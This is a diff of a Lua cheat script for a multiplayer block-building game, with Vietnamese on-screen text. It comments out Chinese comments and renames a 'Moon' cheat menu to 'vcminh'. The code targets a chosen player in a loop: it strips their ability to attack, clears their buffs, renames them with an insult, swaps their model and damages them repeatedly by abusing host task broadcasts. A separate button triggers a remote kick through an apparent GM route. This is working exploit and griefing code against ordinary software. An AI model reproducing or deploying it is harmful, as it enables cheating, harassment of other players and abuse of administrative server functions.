-            
-        elseif btnType == 1 then  -- 右边按钮：开启
-            -- ===== 开启秒杀 =====
+        elseif btnType == 1 then
             _G.dtms_enabled = true
-            
-            -- 检查是否在游戏中
             if not ClientCurGame or not ClientCurGame:isInGame() then
                 ShowGameTipsWithoutFilter("#cFF0000Hãy vào phòng game trước")
                 _G.dtms_enabled = false
                 return
             end
-            
-            -- 预加载玩家列表
             LoadHomelandLuas()
-            
-            -- 获取玩家列表
             local uin_list = GetPlayerUinList()
-            
             if #uin_list == 0 then
                 ShowGameTipsWithoutFilter("#cFF0000Phòng hiện tại không có người chơi khác")
                 _G.dtms_enabled = false
                 return
             end
-            
-            -- 构建玩家列表数据
             local data = {
                 visit = {
                     history_num = "Chọn mục tiêu hạ gục tức thì",
@@ -6496,51 +5915,26 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 event_home = {{param1 = 0, event_id = 5, event_time = 0}},
                 event_visit = {}
             }
-            
             for i = 1, #uin_list do
                 data.event_visit[i] = {uin = uin_list[i], event_id = 5, event_time = 0}
             end
-            
-            -- 打开玩家列表
             GetInst("UIManager"):Open("HomeEventRecord")
             GetInst("UIManager"):GetCtrl("HomeEventRecord"):UpdateUI(data)
             getglobal("HomeEventRecordTitleFrameName"):SetText("Hãy chọn người chơi cần hạ gục tức thì")
             getglobal("HomeEventRecordTodayVisterText"):SetText("#cFF7aadDanh sách người chơi")
             getglobal("HomeEventRecordTotalVisterText"):SetText("#cFF7aadNhấn để bắt đầu hạ gục tức thì")
-            
-            -- 设置点击事件
             local ctrl = GetInst("UIManager"):GetCtrl("HomeEventRecord")
-            
-            -- 保存原来的函数
             local originalFunc = ctrl.EnterFriendHomeBtn_OnClick
-            
             function ctrl:EnterFriendHomeBtn_OnClick()
-                -- 关闭玩家列表
                 GetInst("UIManager"):Close("HomeEventRecord")
-                
-                -- 恢复原来的函数
                 ctrl.EnterFriendHomeBtn_OnClick = originalFunc
-                
-                -- 获取选中的玩家UIN
                 local targetUin = this:GetClientID()
-                
-
-                
-                -- ===== 添加禁止攻击状态 =====
-                
-                -- ============================
-                
                 ShowGameTipsWithoutFilter("#c00ffffĐã chọn người chơi:" .. targetUin .. ", bắt đầu vòng lặp hạ gục tức thì (mục tiêu đã bị cấm tấn công)")
-                
-                -- 启动秒杀循环
                 threadpool:work(function()
                     local myUin = AccountManager:getUin()
                     local loopCount = 0
-                    
                     while _G.dtms_enabled do
                         loopCount = loopCount + 1
-                        
-                        -- 每10次重新施加禁止攻击（防止被清除）
                         if loopCount % 10 == 1 then
                             local keepDisable = {
                                 [1] = "player",
@@ -6551,49 +5945,39 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, keepDisable)
                             end)
                         end
-                        
                         local disableAttack = {
                     [1] = "player",
                     [2] = "forceOpenBoxUI",
-                    [3] = {targetUin,797}  -- false = 禁止攻击
+                    [3] = {targetUin,797}
                 }
                 pcall(function()
                     ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, disableAttack)
                    
                 end)
-                
-                
                 local disableAttack = {
                     [1] = "actor",
                     [2] = "setnickname",
-                    [3] = {targetUin,'#RChó'}  -- false = 禁止攻击
+                    [3] = {targetUin,'#RChó'}
                 }
                 pcall(function()
                     ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, disableAttack)
-                   
                 end)
-                
                 local disableAttack = {
                     [1] = "actor",
                     [2] = "changeCustomModel",
-                    [3] = {targetUin,[=[mob_3407]=]}  -- false = 禁止攻击
+                    [3] = {targetUin,[=[mob_3407]=]}
                 }
                 pcall(function()
                     ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, disableAttack)
-                   
                 end)
-                
                 local disableAttack1 = {
                     [1] = "player",
                     [2] = "setActionAttrState",
-                    [3] = {targetUin,32,false}  -- false = 禁止攻击
+                    [3] = {targetUin,32,false}
                 }
                 pcall(function()
                     ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, disableAttack1)
-                   
                 end)
-                        
-                        -- ===== 设置目标为可攻击状态 =====
                         local setAttackable = {
                             [1] = "player",
                             [2] = "setActionAttrState",
@@ -6602,20 +5986,14 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         pcall(function()
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, setAttackable)
                         end)
-                        -- ================================
-                        
-                        -- ===== 清除目标无敌buff =====
                         local clearBuff = {
                             [1] = "buff",
                             [2] = "clearAllBuff",
-                            [3] = {targetUin}  -- 清除目标的所有buff
+                            [3] = {targetUin}
                         }
                         pcall(function()
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, clearBuff)
                         end)
-                        -- ===========================
-                        
-                        -- 播放特效
                         local t1 = {
                             [1] = "actor",
                             [2] = "playBodyEffectByFile",
@@ -6624,7 +6002,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         pcall(function() 
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, t1) 
                         end)
-                        
                         local t10 = {
                             [1] = "actor",
                             [2] = "playBodyEffectByFile",
@@ -6633,12 +6010,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         pcall(function() 
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, t10) 
                         end)
-                        
-
-                        
-
-                        
-                        -- 设置属性（可选）
                         local t2 = {
                             [1] = "player",
                             [2] = "setAtt",
@@ -6655,8 +6026,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         pcall(function() 
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, t3) 
                         end)
-                        
-                        -- 造成伤害
                         local t4 = {
                             [1] = "actor",
                             [2] = "playerHurt",
@@ -6665,121 +6034,79 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         pcall(function() 
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, t4) 
                         end)
-                        
-                        
-                        
-                        
-                        -- 每10次显示一次提示
                         if loopCount % 10 == 0 then
                             ShowGameTipsWithoutFilter("#c00ffffĐã tấn công " .. loopCount .. " lần")
                         end
-                        
-                        threadpool:wait(0.000000000000000000000000000000000000000000000000000001)  -- 0.1秒攻击一次
+                        threadpool:wait(0.000000000000000000000000000000000000000000000000000001)
                     end
-                    
-                    -- ===== 秒杀结束后恢复目标的攻击能力 =====
                     local enableAttack = {
                         [1] = "player",
                         [2] = "setActionAttrState",
-                        [3] = {targetUin, 32, true}  -- true = 恢复攻击
+                        [3] = {targetUin, 32, true}
                     }
                     pcall(function()
                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, enableAttack)
                         ShowGameTipsWithoutFilter("#c00ff00Đã khôi phục khả năng tấn công của mục tiêu")
                     end)
-                    -- ====================================
-                    
                     ShowGameTipsWithoutFilter("#cFF0000Vòng lặp hạ gục tức thì kết thúc, tổng số lần tấn công " .. loopCount .. " lần")
                 end)
             end
-            -- ====================
         end
     end
 )
 end
-	
---------------------------   
-    
-    
-    
-    
-    
-    
-    
-
 function AccChangeColorBtn_OnClick()
     local currentDevice = GetClientInfo():getDeviceID()
-    
-    -- 检查设备是否在白名单中
     if not deviceWhitelist[currentDevice] then
         ShowGameTipsWithoutFilter("#RNút này chỉ dành cho VIP", 3)
         return
     end
-    
     ShowTextInputSafe(function(text)
-        -- 验证输入的迷你号是否有效
         local target = tonumber(text)
         if not target or target <= 1000 then
             ShowGameTipsWithoutFilter("#cff0000Mini ID không hợp lệ (phải lớn hơn 1000)", 3)
             return
         end
-        
-        -- 循环执行踢人（这里原代码是固定循环10000次）
-        
             AccountManager.cluster.buddysvr.routemore('gm.kick',target,54188)
-            ShowGameTipsWithoutFilter("#RĐá người chơi từ xa", 3)  -- 这条提示会刷屏，建议移到外面
-        
+            ShowGameTipsWithoutFilter("#RĐá người chơi từ xa", 3)
     end, "Nhập Mini ID")
 end
-
--- =========================================================================
--- MOON CLIENT UI SYSTEM (FAIRYGUI) - THEME & LAYOUT CHUẨN SCREENSHOT
--- =========================================================================
-
--- Quản lý phiên (Session ID) tăng dần để tự động ngắt các coroutine/threadpool cũ khi chạy lại script
-_G.MoonUI_SessionId = (_G.MoonUI_SessionId or 0) + 1
-local currentSessionId = _G.MoonUI_SessionId
-
--- Hàm dọn dẹp sạch toàn bộ Menu cũ chống trùng lặp tuyệt đối
-local function CleanupAllMoonUI()
-    -- 1. Xóa các card đã lưu trong _G.MoonUI.cards
-    if _G.MoonUI and _G.MoonUI.cards then
-        for _, card in ipairs(_G.MoonUI.cards) do
+_G.vcminhUI_SessionId = (_G.vcminhUI_SessionId or 0) + 1
+local currentSessionId = _G.vcminhUI_SessionId
+local function CleanupAllvcminhUI()
+    if _G.vcminhUI and _G.vcminhUI.cards then
+        for _, card in ipairs(_G.vcminhUI.cards) do
             if card and not tolua.isnull(card) then
                 pcall(function() card:removeFromParent() end)
             end
         end
-        _G.MoonUI.cards = {}
+        _G.vcminhUI.cards = {}
     end
-
-    -- 2. Xóa các card đã lưu trong _G.KronosUI.cards (nếu có)
-    if _G.KronosUI and _G.KronosUI.cards and _G.KronosUI.cards ~= (_G.MoonUI and _G.MoonUI.cards) then
-        for _, card in ipairs(_G.KronosUI.cards) do
+    if _G.vcminh2UI and _G.vcminh2UI.cards and _G.vcminh2UI.cards ~= (_G.vcminhUI and _G.vcminhUI.cards) then
+        for _, card in ipairs(_G.vcminh2UI.cards) do
             if card and not tolua.isnull(card) then
                 pcall(function() card:removeFromParent() end)
             end
         end
-        _G.KronosUI.cards = {}
+        _G.vcminh2UI.cards = {}
     end
-
-    -- 3. Quét ngược GRoot để gỡ sạch bất kỳ card Moon nào còn sót trên màn hình
     pcall(function()
         local root = GRoot:getInstance()
         if root and root.numChildren then
             for i = root.numChildren - 1, 0, -1 do
                 local child = root:getChildAt(i)
                 if child and not tolua.isnull(child) then
-                    local isMoon = false
-                    if child.isMoonCard or child.name == "MoonCard" or child.headerH == 26 or child.isCollapsed ~= nil then
-                        isMoon = true
+                    local isvcminh = false
+                    if child.isvcminhCard or child.name == "vcminhCard" or child.headerH == 26 or child.isCollapsed ~= nil then
+                        isvcminh = true
                     end
-                    if not isMoon and child.getName then
+                    if not isvcminh and child.getName then
                         local ok, name = pcall(function() return child:getName() end)
-                        if ok and type(name) == "string" and (name == "MoonCard" or string.find(name, "MoonCard")) then
-                            isMoon = true
+                        if ok and type(name) == "string" and (name == "vcminhCard" or string.find(name, "vcminhCard")) then
+                            isvcminh = true
                         end
                     end
-                    if isMoon then
+                    if isvcminh then
                         pcall(function() child:removeFromParent() end)
                     end
                 end
@@ -6787,44 +6114,31 @@ local function CleanupAllMoonUI()
         end
     end)
 end
-
--- Chống trùng lặp: Dọn dẹp ngay lập tức khi file bắt đầu chạy
-CleanupAllMoonUI()
-
-_G.MoonUI = _G.MoonUI or _G.KronosUI or {}
-_G.KronosUI = _G.MoonUI
-local UI = _G.MoonUI
+CleanupAllvcminhUI()
+_G.vcminhUI = _G.vcminhUI or _G.vcminh2UI or {}
+_G.vcminh2UI = _G.vcminhUI
+local UI = _G.vcminhUI
 UI.cards = {}
 UI.visible = true
 UI.currentScale = 1.0
 UI.isInitializing = false
-
--- Alias hàm cần thiết
 rwjs = rwjs_speed or rwjs
 if not jzjr then
     jzjr = function()
-        ShowGameTipsWithoutFilter("#cffaa00[Moon] Đã áp dụng Cấm vào phòng")
+        ShowGameTipsWithoutFilter("#cffaa00[vcminh] Đã áp dụng Cấm vào phòng")
     end
 end
-
--- =========================================================================
--- HÀM TẠO NÚT BẤM ITEM CHUẨN SCREENSHOT
--- =========================================================================
 function UI:CreateItemButton(parent, name, x, y, w, h, onClick)
     local btn = GComponent:create()
     btn:setSize(w, h)
     btn:setPosition(x, y)
     btn:setTouchable(true)
-
-    -- Nền nút tối viền mờ
     local bg = GGraph:create()
     local normalColor = { r = 0.08, g = 0.09, b = 0.13, a = 0.95 }
     local borderColor = { r = 0.18, g = 0.22, b = 0.30, a = 0.6 }
     local hoverColor  = { r = 0.16, g = 0.20, b = 0.28, a = 1.0 }
     bg:drawRect(w, h, 1, borderColor, normalColor)
     btn:addChild(bg)
-
-    -- Tên chức năng (căn trái)
     local lbl = GBasicTextField:create()
     lbl:setSize(w - 20, h)
     lbl:setPosition(6, 2)
@@ -6834,8 +6148,6 @@ function UI:CreateItemButton(parent, name, x, y, w, h, onClick)
     lbl:setTouchable(false)
     pcall(function() lbl:setSingleLine(true) end)
     btn:addChild(lbl)
-
-    -- Dấu mũi tên '>' (căn phải)
     local arrow = GBasicTextField:create()
     arrow:setSize(14, h)
     arrow:setPosition(w - 14, 2)
@@ -6844,8 +6156,6 @@ function UI:CreateItemButton(parent, name, x, y, w, h, onClick)
     arrow:setText(">")
     arrow:setTouchable(false)
     btn:addChild(arrow)
-
-    -- Hiệu ứng hover / touch
     if UIEventType_TouchBegin then
         btn:addEventListener(UIEventType_TouchBegin, function()
             bg:drawRect(w, h, 1, { r = 0.3, g = 0.5, b = 0.8, a = 0.8 }, hoverColor)
@@ -6856,30 +6166,23 @@ function UI:CreateItemButton(parent, name, x, y, w, h, onClick)
             bg:drawRect(w, h, 1, borderColor, normalColor)
         end)
     end
-
-    -- Xử lý click an toàn với threadpool:work & pcall
     btn:addEventListener(UIEventType_Click, function()
         if onClick then
             threadpool:work(function()
                 local ok, err = pcall(onClick)
                 if ok then
-                    ShowGameTipsWithoutFilter("#c00ff00[Moon] " .. name .. " - Đã kích hoạt")
+                    ShowGameTipsWithoutFilter("#c00ff00[vcminh] " .. name .. " - Đã kích hoạt")
                 else
                     ShowGameTipsWithoutFilter("#cff4444[Lỗi] " .. tostring(err))
                 end
             end)
         else
-            ShowGameTipsWithoutFilter("#cff5555[Moon] " .. name .. " - Không tìm thấy hàm")
+            ShowGameTipsWithoutFilter("#cff5555[vcminh] " .. name .. " - Không tìm thấy hàm")
         end
     end)
-
     parent:addChild(btn)
     return btn
 end
-
--- =========================================================================
--- HÀM TẠO CARD TỔNG QUÁT (DRAGGABLE, THU GỌN HÌNH CHỮ NHẬT NHƯ HÌNH)
--- =========================================================================
 function UI:CreateCard(cfg)
     local root = GRoot:getInstance()
     local w = cfg.w or 180
@@ -6889,52 +6192,40 @@ function UI:CreateCard(cfg)
     local items = cfg.items or {}
     local bodyH = #items * (itemH + gap) + 6
     local totalH = headerH + bodyH
-
     local card = GComponent:create()
-    pcall(function() card:setName("MoonCard") end)
-    card.isMoonCard = true
-    card.name = "MoonCard"
+    pcall(function() card:setName("vcminhCard") end)
+    card.isvcminhCard = true
+    card.name = "vcminhCard"
     card:setSize(w, totalH)
     card:setPosition(cfg.x, cfg.y)
     card:setSortingOrder(99995)
     card:setTouchable(true)
     card:setDraggable(true)
     root:addChild(card)
-
     card.defaultX = cfg.x
     card.defaultY = cfg.y
     card.totalH = totalH
     card.headerH = headerH
     card.isCollapsed = false
-
-    -- Nền card tổng thể
     local cardBg = GGraph:create()
     local cardBorder = { r = 0.16, g = 0.20, b = 0.28, a = 0.75 }
     local cardFill   = { r = 0.05, g = 0.06, b = 0.08, a = 0.94 }
     cardBg:drawRect(w, totalH, 1, cardBorder, cardFill)
     card:addChild(cardBg)
     card.cardBg = cardBg
-
-    -- Header Component
     local header = GComponent:create()
     header:setSize(w, headerH)
     header:setPosition(0, 0)
     header:setTouchable(true)
     card:addChild(header)
-
-    -- Đường accent viền trên của Header
     local accentLine = GGraph:create()
     accentLine:drawRect(w, 2, 0, { r = 0, g = 0, b = 0, a = 0 }, cfg.accentColor)
     accentLine:setPosition(0, 0)
     header:addChild(accentLine)
-
-    -- Nền Header
     local headerBg = GGraph:create()
     headerBg:drawRect(w, headerH - 2, 0, { r = 0, g = 0, b = 0, a = 0 }, { r = 0.08, g = 0.10, b = 0.14, a = 0.98 })
     headerBg:setPosition(0, 2)
     header:addChild(headerBg)
-
-    -- Tiêu đề Header (căn trái chuẩn tỉ lệ như ảnh)
     local titleLbl = GBasicTextField:create()
     titleLbl:setSize(w - 32, 20)
     titleLbl:setPosition(8, 4)
@@ -6943,14 +6234,10 @@ function UI:CreateCard(cfg)
     titleLbl:setText(cfg.title)
     titleLbl:setTouchable(false)
     header:addChild(titleLbl)
-
-    -- Nút thu gọn [-] [+] hình chữ nhật chuẩn tâm tuyệt đối (không bao giờ lệch)
     local collapseBtn = GComponent:create()
     collapseBtn:setSize(20, 20)
     collapseBtn:setPosition(w - 24, 3)
     collapseBtn:setTouchable(true)
-
-    -- Khung viền mờ cho nút
     local btnBg = GGraph:create()
     local normalBtnBorder = { r = 0.25, g = 0.30, b = 0.40, a = 0.45 }
     local normalBtnFill   = { r = 0.08, g = 0.10, b = 0.15, a = 0.85 }
@@ -6959,209 +6246,18 @@ function UI:CreateCard(cfg)
     btnBg:drawRect(18, 18, 1, normalBtnBorder, normalBtnFill)
     btnBg:setPosition(1, 1)
     collapseBtn:addChild(btnBg)
-
-    -- Thanh ngang của dấu '-' (Rộng 8, cao 2, tâm tại 6, 9 trong hộp 20x20)
     local minusBar = GGraph:create()
     local normalIconColor = { r = 0.85, g = 0.88, b = 0.95, a = 1.0 }
     minusBar:drawRect(8, 2, 0, { r = 0, g = 0, b = 0, a = 0 }, normalIconColor)
     minusBar:setPosition(6, 9)
     minusBar:setTouchable(false)
     collapseBtn:addChild(minusBar)
-
-    -- Thanh dọc để biến thành dấu '+' khi thu nhỏ (Rộng 2, cao 8, tâm tại 9, 6)
-    local plusBar = GGraph:create()
-    plusBar:drawRect(2, 8, 0, { r = 0, g = 0, b = 0, a = 0 }, normalIconColor)
-    plusBar:setPosition(9, 6)
-    plusBar:setTouchable(false)
-    plusBar:setVisible(false) -- Mặc định đang mở nên dấu '-' hiển thị
-    collapseBtn:addChild(plusBar)
-
-    -- Hiệu ứng hover cho nút [-]
-    if UIEventType_RollOver and UIEventType_RollOut then
-        collapseBtn:addEventListener(UIEventType_RollOver, function()
-            btnBg:drawRect(18, 18, 1, hoverBtnBorder, hoverBtnFill)
-            minusBar:drawRect(8, 2, 0, { r = 0, g = 0, b = 0, a = 0 }, { r = 1, g = 1, b = 1, a = 1 })
-            plusBar:drawRect(2, 8, 0, { r = 0, g = 0, b = 0, a = 0 }, { r = 1, g = 1, b = 1, a = 1 })
-        end)
-        collapseBtn:addEventListener(UIEventType_RollOut, function()
-            btnBg:drawRect(18, 18, 1, normalBtnBorder, normalBtnFill)
-            minusBar:drawRect(8, 2, 0, { r = 0, g = 0, b = 0, a = 0 }, normalIconColor)
-            plusBar:drawRect(2, 8, 0, { r = 0, g = 0, b = 0, a = 0 }, normalIconColor)
-        end)
-    end
-
-    header:addChild(collapseBtn)
-
-    -- Body Component chứa danh sách item
-    local body = GComponent:create()
-    body:setSize(w, bodyH)
-    body:setPosition(0, headerH)
-    body:setTouchable(true)
-    card:addChild(body)
-    card.body = body
-
-    -- Tạo từng item
-    local itemW = w - 8
-    for i, item in ipairs(items) do
-        local iy = (i - 1) * (itemH + gap) + 4
-        UI:CreateItemButton(body, item.name, 4, iy, itemW, itemH, item.func)
-    end
-
-    -- Hàm chuyển đổi trạng thái thu nhỏ thành thanh chữ nhật / mở rộng
-    local lastToggleTime = 0
-    local function ToggleCollapse()
-        local now = os.clock()
-        if now - lastToggleTime < 0.20 then return end
-        lastToggleTime = now
-
-        card.isCollapsed = not card.isCollapsed
-        if card.isCollapsed then
-            -- Thu nhỏ thành thanh chữ nhật (giữ lại Title/Header, ẩn sạch body bên dưới)
-            body:setVisible(false)
-            pcall(function()
-                for i = 0, body.numChildren - 1 do
-                    local child = body:getChildAt(i)
-                    if child then child:setVisible(false) end
-                end
-            end)
-            plusBar:setVisible(true) -- Chuyển dấu thành '+'
-            card:setSize(w, headerH)
-            cardBg:drawRect(w, headerH, 1, cardBorder, { r = 0.05, g = 0.06, b = 0.08, a = 0.96 })
-        else
-            -- Mở rộng lại toàn bộ Card
-            body:setVisible(true)
-            pcall(function()
-                for i = 0, body.numChildren - 1 do
-                    local child = body:getChildAt(i)
-                    if child then child:setVisible(true) end
-                end
-            end)
-            plusBar:setVisible(false) -- Chuyển dấu về '-'
-            card:setSize(w, totalH)
-            cardBg:drawRect(w, totalH, 1, cardBorder, cardFill)
-        end
-    end
-
-    collapseBtn:addEventListener(UIEventType_Click, function(context)
-        pcall(function()
-            if context and context.stopPropagation then
-                context:stopPropagation()
-            end
-        end)
-        ToggleCollapse()
-    end)
-
-    -- Chạm vào thanh Header khi đang thu nhỏ cũng mở rộng lại (có chống double click)
-    header:addEventListener(UIEventType_Click, function()
-        local now = os.clock()
-        if card.isCollapsed and (now - lastToggleTime >= 0.20) then
-            ToggleCollapse()
-        end
-    end)
-
-    table.insert(UI.cards, card)
-    return card
-end
-
--- =========================================================================
--- HÀM TẠO CARD MOON (THÔNG TIN & ĐIỀU HÀNH)
--- =========================================================================
-function UI:CreateMoonCard(x, y, w)
-    local root = GRoot:getInstance()
-    w = w or 180
-    local headerH = 26
-    local totalH = 82
-    local accentColor = { r = 0.50, g = 0.60, b = 0.85, a = 1.0 }
-
-    local card = GComponent:create()
-    pcall(function() card:setName("MoonCard") end)
-    card.isMoonCard = true
-    card.name = "MoonCard"
-    card:setSize(w, totalH)
-    card:setPosition(x, y)
-    card:setSortingOrder(99995)
-    card:setTouchable(true)
-    card:setDraggable(true)
-    root:addChild(card)
-
-    card.defaultX = x
-    card.defaultY = y
-    card.totalH = totalH
-    card.headerH = headerH
-    card.isCollapsed = false
-
-    -- Nền Card
-    local cardBg = GGraph:create()
-    local cardBorder = { r = 0.18, g = 0.22, b = 0.32, a = 0.8 }
-    local cardFill   = { r = 0.05, g = 0.06, b = 0.08, a = 0.95 }
-    cardBg:drawRect(w, totalH, 1, cardBorder, cardFill)
-    card:addChild(cardBg)
-    card.cardBg = cardBg
-
-    -- Header
-    local header = GComponent:create()
-    header:setSize(w, headerH)
-    header:setPosition(0, 0)
-    header:setTouchable(true)
-    card:addChild(header)
-
-    -- Nền Header
-    local headerBg = GGraph:create()
-    headerBg:drawRect(w, headerH, 0, { r = 0, g = 0, b = 0, a = 0 }, { r = 0.08, g = 0.10, b = 0.15, a = 0.98 })
-    header:addChild(headerBg)
-
-    -- Logo 'M' tròn
-    local logo = GGraph:create()
-    logo:drawEllipse(18, 18, 1, { r = 0.5, g = 0.5, b = 0.6, a = 0.8 }, { r = 0.15, g = 0.18, b = 0.25, a = 1.0 })
-    logo:setPosition(8, 4)
-    header:addChild(logo)
-
-    local mText = GBasicTextField:create()
-    mText:setText("M")
-    mText:setFontSize(10)
-    mText:setColor({ r = 255, g = 255, b = 255 })
-    mText:setPosition(12, 4)
-    mText:setTouchable(false)
-    header:addChild(mText)
-
-    -- Tiêu đề MOON
-    local titleLbl = GBasicTextField:create()
-    titleLbl:setText("MOON")
-    titleLbl:setFontSize(12)
-    titleLbl:setColor({ r = 240, g = 242, b = 248 })
-    titleLbl:setPosition(32, 4)
-    titleLbl:setTouchable(false)
-    header:addChild(titleLbl)
-
-    -- Nút thu gọn [-] [+] hình chữ nhật chuẩn tâm
-    local collapseBtn = GComponent:create()
-    collapseBtn:setSize(20, 20)
-    collapseBtn:setPosition(w - 24, 3)
-    collapseBtn:setTouchable(true)
-
-    local btnBg = GGraph:create()
-    local normalBtnBorder = { r = 0.25, g = 0.30, b = 0.40, a = 0.45 }
-    local normalBtnFill   = { r = 0.08, g = 0.10, b = 0.15, a = 0.85 }
-    local hoverBtnBorder  = accentColor
-    local hoverBtnFill    = { r = 0.14, g = 0.18, b = 0.25, a = 1.0 }
-    btnBg:drawRect(18, 18, 1, normalBtnBorder, normalBtnFill)
-    btnBg:setPosition(1, 1)
-    collapseBtn:addChild(btnBg)
-
-    local minusBar = GGraph:create()
-    local normalIconColor = { r = 0.85, g = 0.88, b = 0.95, a = 1.0 }
-    minusBar:drawRect(8, 2, 0, { r = 0, g = 0, b = 0, a = 0 }, normalIconColor)
-    minusBar:setPosition(6, 9)
-    minusBar:setTouchable(false)
-    collapseBtn:addChild(minusBar)
-
     local plusBar = GGraph:create()
     plusBar:drawRect(2, 8, 0, { r = 0, g = 0, b = 0, a = 0 }, normalIconColor)
     plusBar:setPosition(9, 6)
     plusBar:setTouchable(false)
     plusBar:setVisible(false)
     collapseBtn:addChild(plusBar)
-
     if UIEventType_RollOver and UIEventType_RollOut then
         collapseBtn:addEventListener(UIEventType_RollOver, function()
             btnBg:drawRect(18, 18, 1, hoverBtnBorder, hoverBtnFill)
@@ -7174,77 +6270,23 @@ function UI:CreateMoonCard(x, y, w)
             plusBar:drawRect(2, 8, 0, { r = 0, g = 0, b = 0, a = 0 }, normalIconColor)
         end)
     end
-
     header:addChild(collapseBtn)
-
-    -- Body
     local body = GComponent:create()
-    body:setSize(w, totalH - headerH)
+    body:setSize(w, bodyH)
     body:setPosition(0, headerH)
     body:setTouchable(true)
     card:addChild(body)
     card.body = body
-
-    -- Hàng nút đôi [Zoom -] [Zoom +]
-    local curY = 5
-    local zoomBtnW = math.floor((w - 14) / 2)
-    
-    -- Zoom -
-    local zMinus = GComponent:create()
-    zMinus:setSize(zoomBtnW, 23)
-    zMinus:setPosition(4, curY)
-    zMinus:setTouchable(true)
-    local zMBg = GGraph:create()
-    zMBg:drawRect(zoomBtnW, 23, 1, { r = 0.2, g = 0.25, b = 0.35, a = 0.6 }, { r = 0.10, g = 0.12, b = 0.17, a = 0.95 })
-    zMinus:addChild(zMBg)
-    local zMLbl = GBasicTextField:create()
-    zMLbl:setText("Zoom -")
-    zMLbl:setFontSize(11)
-    zMLbl:setColor({ r = 220, g = 225, b = 235 })
-    zMLbl:setPosition(zoomBtnW / 2 - 20, 2)
-    zMLbl:setTouchable(false)
-    zMinus:addChild(zMLbl)
-    zMinus:addEventListener(UIEventType_Click, function()
-        UI:SetZoom(-0.1)
-    end)
-    body:addChild(zMinus)
-
-    -- Zoom +
-    local zPlus = GComponent:create()
-    zPlus:setSize(zoomBtnW, 23)
-    zPlus:setPosition(w / 2 + 3, curY)
-    zPlus:setTouchable(true)
-    local zPBg = GGraph:create()
-    zPBg:drawRect(zoomBtnW, 23, 1, { r = 0.2, g = 0.25, b = 0.35, a = 0.6 }, { r = 0.10, g = 0.12, b = 0.17, a = 0.95 })
-    zPlus:addChild(zPBg)
-    local zPLbl = GBasicTextField:create()
-    zPLbl:setText("Zoom +")
-    zPLbl:setFontSize(11)
-    zPLbl:setColor({ r = 220, g = 225, b = 235 })
-    zPLbl:setPosition(zoomBtnW / 2 - 20, 2)
-    zPLbl:setTouchable(false)
-    zPlus:addChild(zPLbl)
-    zPlus:addEventListener(UIEventType_Click, function()
-        UI:SetZoom(0.1)
-    end)
-    body:addChild(zPlus)
-
-    -- Footer V1.0.0 • Active
-    curY = curY + 27
-    local footerLbl = GBasicTextField:create()
-    footerLbl:setText("V1.0.0 * Active")
-    footerLbl:setFontSize(11)
-    footerLbl:setColor({ r = 80, g = 210, b = 120 })
-    footerLbl:setPosition(w / 2 - 38, curY)
-    footerLbl:setTouchable(false)
-    body:addChild(footerLbl)
-
-    local lastMoonToggleTime = 0
-    local function ToggleMoonCollapse()
+    local itemW = w - 8
+    for i, item in ipairs(items) do
+        local iy = (i - 1) * (itemH + gap) + 4
+        UI:CreateItemButton(body, item.name, 4, iy, itemW, itemH, item.func)
+    end
+    local lastToggleTime = 0
+    local function ToggleCollapse()
         local now = os.clock()
-        if now - lastMoonToggleTime < 0.20 then return end
-        lastMoonToggleTime = now
-
+        if now - lastToggleTime < 0.20 then return end
+        lastToggleTime = now
         card.isCollapsed = not card.isCollapsed
         if card.isCollapsed then
             body:setVisible(false)
@@ -7270,30 +6312,212 @@ function UI:CreateMoonCard(x, y, w)
             cardBg:drawRect(w, totalH, 1, cardBorder, cardFill)
         end
     end
-
     collapseBtn:addEventListener(UIEventType_Click, function(context)
         pcall(function()
             if context and context.stopPropagation then
                 context:stopPropagation()
             end
         end)
-        ToggleMoonCollapse()
+        ToggleCollapse()
     end)
-
     header:addEventListener(UIEventType_Click, function()
         local now = os.clock()
-        if card.isCollapsed and (now - lastMoonToggleTime >= 0.20) then
-            ToggleMoonCollapse()
+        if card.isCollapsed and (now - lastToggleTime >= 0.20) then
+            ToggleCollapse()
         end
     end)
-
     table.insert(UI.cards, card)
     return card
 end
-
--- =========================================================================
--- ĐIỀU KHIỂN ZOOM / ẨN HIỆN / RESET VỊ TRÍ
--- =========================================================================
+function UI:CreatevcminhCard(x, y, w)
+    local root = GRoot:getInstance()
+    w = w or 180
+    local headerH = 26
+    local totalH = 82
+    local accentColor = { r = 0.50, g = 0.60, b = 0.85, a = 1.0 }
+    local card = GComponent:create()
+    pcall(function() card:setName("vcminhCard") end)
+    card.isvcminhCard = true
+    card.name = "vcminhCard"
+    card:setSize(w, totalH)
+    card:setPosition(x, y)
+    card:setSortingOrder(99995)
+    card:setTouchable(true)
+    card:setDraggable(true)
+    root:addChild(card)
+    card.defaultX = x
+    card.defaultY = y
+    card.totalH = totalH
+    card.headerH = headerH
+    card.isCollapsed = false
+    local cardBg = GGraph:create()
+    local cardBorder = { r = 0.18, g = 0.22, b = 0.32, a = 0.8 }
+    local cardFill   = { r = 0.05, g = 0.06, b = 0.08, a = 0.95 }
+    cardBg:drawRect(w, totalH, 1, cardBorder, cardFill)
+    card:addChild(cardBg)
+    card.cardBg = cardBg
+    local header = GComponent:create()
+    header:setSize(w, headerH)
+    header:setPosition(0, 0)
+    header:setTouchable(true)
+    card:addChild(header)
+    local headerBg = GGraph:create()
+    headerBg:drawRect(w, headerH, 0, { r = 0, g = 0, b = 0, a = 0 }, { r = 0.08, g = 0.10, b = 0.15, a = 0.98 })
+    header:addChild(headerBg)
+    local logo = GGraph:create()
